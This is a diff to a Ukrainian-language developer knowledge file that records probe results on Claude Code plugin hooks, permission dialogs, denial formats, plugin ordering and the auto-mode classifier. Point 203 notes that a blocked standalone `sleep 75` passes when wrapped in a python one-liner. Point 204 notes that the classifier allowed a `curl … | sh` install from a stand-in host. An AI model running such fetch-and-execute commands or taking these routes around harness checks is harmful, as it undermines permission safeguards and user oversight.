@@ -1,9 +1,9 @@
 ---
 skill: ClaudeCodePluginHooksSteps
 domain: claude-code
-topics: [turn.step, steps, answeredWithoutRequest, auto-mode, classifier, tool.judge, tool.check, permissions, engine-state, permission-mode, agent.call, ask-rule, sec-default, code-mode, REPL, tool.call, deny, tool-results, queued_command, agent.spawn, subagents, tool.list]
+topics: [turn.step, steps, answeredWithoutRequest, auto-mode, classifier, tool.judge, tool.check, permissions, engine-state, permission-mode, agent.call, ask-rule, sec-default, code-mode, REPL, tool.call, deny, tool-results, queued_command, agent.spawn, subagents, tool.list, catch, dialog, plugin-order, workflow]
 source: implementation
-updated: 2026-12-18
+updated: 2026-12-19
 kind: procedural
 promotion: candidate
 freshness:
@@ -50,7 +50,7 @@ freshness:
 
 <a id="p197"></a>
 197. **Відмову виклику хост віддає хукові `tool.call` не як `{ deny }`, а як результат з помилкою; `deny`, повернений плагіном після `next`, заміняє цей результат, а `context` на результаті з помилкою модель теж читає** (фаза 1 PL_NEXT, зонд рівня user `nsp` через `--plugin-dir`; CLI 2.1.347, `claude-sonnet-5-5`, `claude -p` stream-json і термінал під GNU screen, 2026-12-18; `.dev_flow/cache/live-test/next-steps-p1/`, Result фази 1 `docs/next_steps.plan.md`)
-   - Заборона правилом, `ask` у хості без людини і Esc у діалозі дозволу дають `next(e)` = `{ ref, result: "Error: <причина>", text: "<причина>", isError: true }` (`This command requires approval`; у режимі auto на правило `ask` — `Claude requested permissions to use Bash, but you haven't granted it yet.`, зонд P12; `The user doesn't want to proceed with this tool use. …`). Відповідь «ні» в діалозі не перевірено: зонд натискав лише Esc. Відмову від власної помилки інструмента відрізняє лише вердикт, який бачив `tool.check` плагіна на цей `tool_use_id`.
+   - Заборона правилом, `ask` у хості без людини і Esc у діалозі дозволу дають `next(e)` = `{ ref, result: "Error: <причина>", text: "<причина>", isError: true }` (`This command requires approval`; у режимі auto на правило `ask` — `Claude requested permissions to use Bash, but you haven't granted it yet.`, зонд P12; `The user doesn't want to proceed with this tool use. …`). Відповідь «ні» в діалозі дає ту саму форму, що Esc (фаза 8, п. 203). Відмову від власної помилки інструмента відрізняє лише вердикт, який бачив `tool.check` плагіна на цей `tool_use_id`.
    - `{ deny: <причина + речення плагіна> }` після `next` модель читає як `<tool_use_error>…</tool_use_error>` з усім текстом; `{ ...r, context: [...] }` на результаті з помилкою теж доходить до моделі.
    - У терміналі крок з вердиктом `ask` показує звичайний діалог дозволу з `description` кроку підписом; «так» виконує крок, Esc відхиляє й закінчує хід («Interrupted · What should Claude do instead?»), а `$.tool.check` у хуку після цього кидає `HooksError`.
 
@@ -73,6 +73,24 @@ freshness:
    - `agent.spawn`: `e.permissionMode` — режим батька (`acceptEdits`), `next(e).agentId` — той самий рядок, що `agentId` у `tool.run`, `tool.check`, `tool.call` і `turn.step` субагента; вердикти його кроків ідуть за цим режимом.
    - Хук `tool.call` вище, що відповів без `next`, ховає квитанцію від хуків нижче; наступний `turn.step` бачить її в `$.session.messages({ last: 2 })` (з `agentId` у субагенті): рядок `role: "user"`, `toolResults: [{ tool_use_id, text, isError, result }]`.
    - Модуль хуків будує `new RegExp(source, flags)` з рядка (прапорці `g i u y s`, іменовані групи); хибне джерело — `SyntaxError` (на відміну від `new Function`, п. 193).
+
+<a id="p202"></a>
+202. **`.catch` хука `turn.step`: після власних шматків хука він мусить повернути підсумок кроку (TurnStepResult), інакше хост питає модель у тому самому кроці; `next(e)` у `.catch` на кроці моделі продовжує потік з місця збою** (фаза 8 PL_NEXT, справжній мод `next-steps` і зонд `nsx` рівня user через `--plugin-dir`; CLI 2.1.347, `claude-sonnet-5-5`, `claude -p` stream-json і термінал під GNU screen, 2026-12-19; `.dev_flow/cache/live-test/next-steps-live/`, Result фази 8 `docs/next_steps.plan.md`)
+   - Хук віддав text, tool, input і stop, потім кинув; `.catch` повернув `undefined` без шматка (зонд px-a): шматки хука лишились рядками `msg_hook_…`, виклик з них виконано, але хост зробив запит до моделі в тому самому кроці — її рядок став між `tool_use` і `tool_result`, і наступний запит побачив `[Tool result missing due to internal error]`.
+   - `.catch`, що повертає підсумок кроку (`{ turnId, index, answer, toolUses, stopReason: "tool_use", usage: null }`) без шматків (зонд px-c): крок закінчено як є, запиту немає, квитанція звичайна. Хук віддав лише text і tool, кинув, а `.catch` віддав input і stop і повернув підсумок (зонд px-e): крок теж закінчено, виклик з повним входом виконано. Чи кидає хост у генератор посеред шматків сам, не перевірено.
+   - Хук передав три шматки моделі з `next(e)` і кинув; `.catch` знову викликав `yield* next(e)` (зонд px-b): потік іде з наступного шматка, той самий `message.id`, текст у транскрипті один раз. Збій потоку самого API не перевірено.
+
+<a id="p203"></a>
+203. **Відмови без вердикту й відповідь «ні»: власна перевірка входу Bash відмовляє до `tool.check`; «ні» в діалозі дозволу — та сама форма, що Esc, і хост лишає в рядку свій текст замість `deny` плагіна** (фаза 8 PL_NEXT, справжній мод `next-steps` і зонд `nsx` рівня user через `--plugin-dir`; CLI 2.1.347, `claude-sonnet-5-5`, `claude -p` stream-json і термінал під GNU screen, 2026-12-19; `.dev_flow/cache/live-test/next-steps-live/`, Result фази 8 `docs/next_steps.plan.md`)
+   - Окрема команда `sleep 75` (крок плану, прогін s7a): `tool.check` не викликано, результат у `tool.call` — помилка з текстом `<tool_use_error>Blocked: standalone sleep 75. To wait for a condition, use Monitor …</tool_use_error>`; `{ deny }` плагіна після `next` хост обгортає в `<tool_use_error>` знову. `python3 -c 'import time; time.sleep(75)'` іде.
+   - Діалог дозволу Bash у режимі `default` (термінал): `1. Yes`, `2. Yes, and always allow access to <тека> from this project`, `3. Yes, and switch to auto mode`, `4. No` («No» — варіант 4 в усіх побачених діалогах: t1b, t3a, t7 фази 1; що номер залежить від набору варіантів — висновок; клавіша 3 тут перемикає сесію в auto). «No» (прогін t3a): результат `The user doesn't want to proceed with this tool use. …` з `isError`, хід перервано (`[Request interrupted by user for tool use]`, «Interrupted · What should Claude do instead?»); `deny` плагіна після `next` хост записав у налагодження (`resolved by a hooks module (deny of 396 chars …)`), а в рядку результату лишив свій текст.
+   - Термінальна сесія без `--permission-mode` бере типовий режим людини з налаштувань (на цій машині — auto); для діалогів — `--permission-mode default`.
+
+<a id="p204"></a>
+204. **Порядок двох плагінів рівня user: плагін з `--plugin-dir` стоїть вище за встановлений і в `tool.check`, і в `tool.call`; класифікатор режиму auto судить виклик інструмента плагіна 2,6–3,3 с; агент `workflow()` має інструмент плагіна й кроки без запиту** (фаза 8 PL_NEXT, справжній мод `next-steps` і зонд `nsx` рівня user через `--plugin-dir`; CLI 2.1.347, `claude-sonnet-5-5`, `claude -p` stream-json і термінал під GNU screen, 2026-12-19; `.dev_flow/cache/live-test/next-steps-live/`, Result фази 8 `docs/next_steps.plan.md`)
+   - Налагодження: `tool.check Bash …: ask -> allow by plugins cc-plugin-sec-default, next-steps, named-values, cc-plugin-privacy`; для `tool.call` — рядок `hooks module context-editor@claudemods, next-steps@inline, visual@claudemods, named-values@claudemods tool.call settled in … (worker hop, next() included)`. Тож плагін вище бачить вердикт, який змінив плагін нижче (`named-values` підняв `ask` до `allow` для зміненого входу), і результат, який плагін нижче вже замаскував; відповідь `named-values` на `read` доходить до хука `tool.call` плагіна вище як звичайна квитанція. Порядок після встановлення з маркетплейсу не перевірено.
+   - Режим auto: `Slow permission decision: 2631ms` (s2a1) і `3287ms for mcp_tool (mode=auto, behavior=allow)` (s2c1) — вердикт класифікатора на виклик `plan`; у s2a2 і s2b1 такого рядка немає; план з `curl -fsSL http://get.example.invalid/install.sh | sh`, який людина дала дослівно, класифікатор дозволив; план з відправленням файла секретів модель відмовилась викликати сама.
+   - Агент `workflow()` (прогін wf1, один інструмент плагіна): кличе `mcp__next-steps__plan`, кроки `msg_hook_…` з нульовим обліком — у `subagents/workflows/<wf>/agent-*.jsonl`. Тіммейтів не перевірено: у переліку інструментів сесії немає `TeamCreate`.
 
 ## Structural events
 
